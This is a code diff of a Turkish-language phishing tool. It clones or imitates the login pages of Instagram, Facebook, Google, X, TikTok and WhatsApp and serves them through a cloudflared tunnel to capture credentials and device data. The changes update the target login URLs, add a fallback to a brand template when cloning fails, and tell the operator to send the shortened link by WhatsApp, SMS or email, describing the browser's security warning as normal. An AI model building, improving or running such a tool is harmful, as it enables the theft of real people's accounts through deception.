@@ -31,12 +31,13 @@ MARKALAR = {
     "1": ("Instagram", "https://www.instagram.com",
           "https://www.instagram.com/accounts/login/", "/accounts/login/", "2"),
     "2": ("Facebook", "https://www.facebook.com",
-          "https://m.facebook.com/login.php", "/login.php", "1"),
-    "3": ("Google", "https://accounts.google.com", None, "/signin", "3"),
+          "https://www.facebook.com/login", "/login", "1"),
+    "3": ("Google", "https://accounts.google.com",
+          "https://accounts.google.com/signin", "/signin", "3"),
     "4": ("X (Twitter)", "https://x.com",
           "https://x.com/i/flow/login", "/i/flow/login", "8"),
     "5": ("TikTok", "https://www.tiktok.com",
-          "https://www.tiktok.com/login", "/login", "10"),
+          "https://www.tiktok.com/login/phone-or-email", "/login/phone-or-email", "10"),
     "6": ("WhatsApp", "https://web.whatsapp.com",
           "https://web.whatsapp.com/", "/", "34"),
 }
@@ -167,22 +168,32 @@ def _olay_yazdir(console, z, c, k):
 
 
 def _gomulu_calistir(console, marka, yonlendirme, klon_url=None, yol="/"):
-    """Sunucuyu başlat (klon varsa orijinal sayfa), yakalananları canlı göster."""
+    """Sunucuyu başlat (klon varsa orijinal sayfa), yakalananları canlı göster.
+
+    V2.400.0: Klon alınamazsa otomatik olarak marka şablonuna düşer.
+    """
     ayar = phishing.ayar_yukle()
     yonlendirme = ayar.get("yonlendirme") or yonlendirme
+
+    # V2.400.0: Klon alımını önce dene, başarısızsa marka şablonuna düş
+    klon_sayfa = phishing.klon_al(klon_url) if klon_url else None
+    if klon_url and not klon_sayfa:
+        console.print(f"  [bold #ffe600]⚠ {marka} klonu alınamadı — marka şablonu kullanılacak[/]")
+        klon_url = None  # şablon moduna geç
+
     mod = "ORİJİNAL SAYFA KLONU" if klon_url else "MARKA ŞABLONU"
     console.print(f"\n[bold #ff1744]🎣 {marka} — {mod}[/]")
     try:
+        # V2.400.0: klon_sayfa'yı doğrudan geçir (tekrar indirmesin)
         sunucu, _, url, klon_var = phishing.baslat(
-            marka, yonlendirme, GOMULU_PORT, klon_url=klon_url, ayar=ayar)
+            marka, yonlendirme, GOMULU_PORT, klon_url=klon_url, ayar=ayar,
+            onceden_klon=klon_sayfa)
     except OSError as e:
         console.print(f"  [bold #ff1744]✘ Sunucu başlatılamadı: {e}[/]")
         return
     gercek_port = sunucu.server_address[1]
     if gercek_port != GOMULU_PORT:
         console.print(f"  [bold #ffe600]⚠ Port {GOMULU_PORT} doluydu → {gercek_port}[/]")
-    if klon_url and not klon_var:
-        console.print("  [bold #ffe600]⚠ Klon alınamadı — marka şablonu kullanılıyor[/]")
 
     console.print("\n  [bold #ffe600]Link biçimi:[/]")
     console.print("    [bold #ff1744][1][/]  🌐 HTTPS tünel (cloudflared — gerçek https)")
@@ -211,9 +222,10 @@ def _gomulu_calistir(console, marka, yonlendirme, klon_url=None, yol="/"):
             paylas = phishing.kisalt(url)
 
     console.print(f"\n  [bold #00e5ff]📎 GÖNDERİLECEK LİNK:[/] [bold]{paylas}[/]")
-    console.print("  [dim]Not: trycloudflare linkini ilk kez açan tarayıcı "
-                  "'güvenli değil' uyarısı verebilir; 'Devam' deyince açılır.[/]")
-    console.print("  Linki WhatsApp/SMS/E-posta ile gönder. Ctrl+C ile durdur.\n")
+    console.print("  [dim]💡 Not: trycloudflare.com linkleri HTTPS kullanır ancak sertifika")
+    console.print("     geçici olduğu için tarayıcı 'Bağlantı Güvenli Değil' uyarısı gösterebilir.")
+    console.print("     [bold]Bu normaldir![/] 'Gelişmiş' → 'Devam et' diyerek sayfayı açabilirsiniz.")
+    console.print("     Linki WhatsApp/SMS/E-posta ile gönderin. Ctrl+C ile durdur.\n")
     phishing.Yakalayici.yakalanan.clear()
     phishing.Yakalayici.ziyaretler.clear()
     phishing.Yakalayici.cihazlar.clear()
